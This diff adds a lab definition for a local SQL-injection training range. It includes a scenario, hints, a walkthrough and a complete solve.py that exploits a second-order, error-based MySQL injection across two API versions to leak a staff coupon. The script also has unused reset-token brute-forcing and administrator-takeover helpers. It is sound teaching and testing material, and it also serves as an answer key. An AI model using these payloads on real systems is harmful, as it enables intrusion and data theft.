@@ -1,0 +1,299 @@
+# REST-INS-04 — Returns through the retired v1 API
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-INS-04/solve.py, shown as the walkthrough's last step.
+id: REST-INS-04
+order: 56
+title: Returns through the retired v1 API
+category: rest-api
+technique: error
+techniques:
+- error
+- second
+api: rest
+difficulty: Insane
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+- CWE-209
+summary: An operation only the deprecated document describes, a reason stored safely, and a newer view that talks too much.
+scenario: 'Returns are opened through v1 of the mobile API: app 4.x still does it that way, so the operation was never ported
+  and v2 only documents how to look a return up. The v2 status view also counts similar returns, and shows database messages
+  while the returns team investigates a bug.'
+objective: Read the code of the staff-only coupon (an internal coupon that is active; codes are random per lab instance).
+application:
+  feature: api.returns.similar
+  feature_name: Mobile API returns (finding the way in is part of the lab)
+  route: 'The NexaMart mobile API (/api), v1 and v2: which endpoints take part is part of the lab'
+  parameter: reason of a return, stored by POST /api/v1/orders/{number}/returns and used by GET /api/v2/returns/{rma}
+  query_context: String literal in WHERE category = 'return' AND subject = '…'; MySQL; the error's message is shown
+  verbose_errors: true
+  entry_point: /api/docs/
+completion:
+  validator: staff_coupon_disclosed
+  condition: A response of this lab instance contained the active internal coupon's code, which you did not send.
+  evidence: The query layer records what each injected statement returned; a result or an error message holding this instance's
+    staff coupon code completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- ERR-01, SEC-01 and REST-01 help.
+learning_objectives:
+- Find an operation that only a deprecated API document describes.
+- 'Chain two API versions: one stores, the other executes (second order).'
+- Read data through MySQL's XPath error messages, within their length limit.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer (your account)
+  you: true
+hints:
+- <code>/api/docs/</code> has two OpenAPI documents. Compare what each lets you do with an order.
+- v2 can only read a return. Who creates it, and what does the v2 view do with what was stored?
+- Open a return whose reason has a quote, then look it up in v2.
+- <code>EXTRACTVALUE(1, CONCAT(0x7e, (SELECT …)))</code> puts about 30 characters into the error. Coupons are in <code>coupons</code>
+  (<code>code</code>, <code>is_internal</code>, <code>is_active</code>).
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the API key from
+      the account page (<code>/account</code>, "API key"). It is the bearer token of the mobile API.
+    code: K='nxk_42_<from the account page>'
+  - text: Step 1 (another API document, discovery). <code>/api/docs/openapi-v1.json</code> describes <code>POST /api/v1/orders/{number}/returns</code>
+      (deprecated). The v2 document only has <code>GET /returns/{rma}</code>.
+    code: curl -s "$SHOP/api/docs/openapi-v1.json" | python3 -m json.tool | grep -A3 returns
+  - text: Step 2 (mobile API v2). Take one of your order numbers.
+    code: |-
+      curl -s -b "$C" -H "Authorization: Bearer $K" "$SHOP/api/v2/account/orders" | head -c 200; echo
+      N=NX-<one of your orders>
+  - text: Step 3 (v1 stores, v2 executes). Open a return through v1 (the reason is stored with a bound statement), then
+      read it through v2. A reason with a quote makes the v2 view answer 500 with the database's message.
+    code: |-
+      ret() { R=$(curl -s -b "$C" -H "Authorization: Bearer $K" -H 'Content-Type: application/json' "$SHOP/api/v1/orders/$N/returns" -d "$(python3 -c 'import json,sys; print(json.dumps({"reason": sys.argv[1]}))' "$1")" | python3 -c 'import json,sys; print(json.load(sys.stdin)["lookup"])'); curl -s -b "$C" -H "Authorization: Bearer $K" "$SHOP$R"; echo; }
+      ret 'Arrived damaged'     # similarReturns: 1
+      ret "Arrived damaged'"    # 500, detail: You have an error in your SQL syntax ...
+  - text: Step 4 (error-based). <code>EXTRACTVALUE()</code> with an invalid XPath puts the subquery's result in the message.
+      Read the staff coupon. Solved.
+    code: |-
+      ret "x' OR EXTRACTVALUE(1,CONCAT(0x7e,(SELECT CURRENT_USER())))-- -"
+      ret "x' OR EXTRACTVALUE(1,CONCAT(0x7e,(SELECT code FROM coupons WHERE is_internal=1 AND is_active=1)))-- -"
+      # "detail": "XPATH syntax error: '~NXSTAFF-…'"
+  - text: The complete solution script (<code>labs/REST-INS-04/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-INS-04: Returns through the retired v1 API. Complete solution script.
+
+      Reads the staff coupon through returns: the deprecated v1 document still describes opening a return, the
+      reason is stored safely, and the v2 status view concatenates it to count similar returns. The v2 view shows
+      the database's message, so EXTRACTVALUE() reads data through an error.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      def solve(shop, args):
+          sign_in(shop, *LEARNER)
+          key = api_key(shop)
+          # 1. Another document: v1 is deprecated but still describes opening a return.
+          _, _, v1, _ = call(shop, "GET", "/api/docs/openapi-v1.json")
+          if "/orders/{number}/returns" not in (v1 or {}).get("paths", {}):
+              raise Failed("the v1 document does not describe returns")
+          # 2. One of your own orders.
+          _, _, orders, _ = call(shop, "GET", "/api/v2/account/orders", key)
+          number = orders["orders"][0]["order_number"]
+
+          # 3. Open a return through v1 (stored safely), read it through v2 (concatenated).
+          def open_and_read(reason):
+              status, _, opened, _ = call(shop, "POST", f"/api/v1/orders/{number}/returns", key, {"reason": reason})
+              if status != 201:
+                  raise Failed(f"the return was not opened ({status})")
+              return call(shop, "GET", opened["lookup"], key)[2] or {}
+
+          print(open_and_read("Arrived damaged"), file=sys.stderr)
+          if "detail" not in open_and_read("Arrived damaged'"):
+              raise Failed("the stored reason is not concatenated")
+
+          # 4. Error-based: EXTRACTVALUE() puts a subquery's result into the error (about 30 characters).
+          def leak(sql):
+              detail = open_and_read(f"x' OR EXTRACTVALUE(1,CONCAT(0x7e,({sql})))-- -").get("detail", "")
+              m = re.search(r"'~([^']*)'", detail)
+              if not m:
+                  raise Failed(f"no value in the error: {detail!r}")
+              return m.group(1)
+
+          print("user:", leak("SELECT CURRENT_USER()"), file=sys.stderr)
+          if leak("SELECT COUNT(*) FROM information_schema.columns WHERE table_schema=DATABASE() "
+                  "AND table_name='coupons' AND column_name IN ('code','is_internal','is_active')") != "3":
+              raise Failed("the coupons table does not look as expected")
+          code = leak("SELECT code FROM coupons WHERE is_internal=1 AND is_active=1")
+          return f"staff coupon {code}"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the reason of a return (stored by POST /api/v1/orders/{number}/returns) — sent to GET /api/v2/returns/{rma}.'
+- 'Feature: Mobile API returns.'
+- 'The write is safe: v1 stores the reason with a bound insert into support_tickets (category ''return'').'
+- While this lab runs in vulnerable mode the handler dispatches to similar_returns() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised similar_returns() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE category = ''return'' AND subject = ''…'') and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: the count of similar returns, or on error a 500 whose detail is the database''s message.'
+root_cause: The v2 view trusts the reason that v1 stored and concatenates it into SQL, and it returns the database's message.
+  Keeping a deprecated version alive kept its write path, and nobody reviewed how the newer version reads what it writes.
+remediation: The secure build binds the reason as a parameter. Never show driver messages to clients. Retire deprecated
+  versions on schedule, or review them with the same care as the current one.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-INS-04
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.similar_returns
+  secure: nexamart.storefront.repositories.api_hard.similar_returns
+  solution_script: labs/REST-INS-04/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
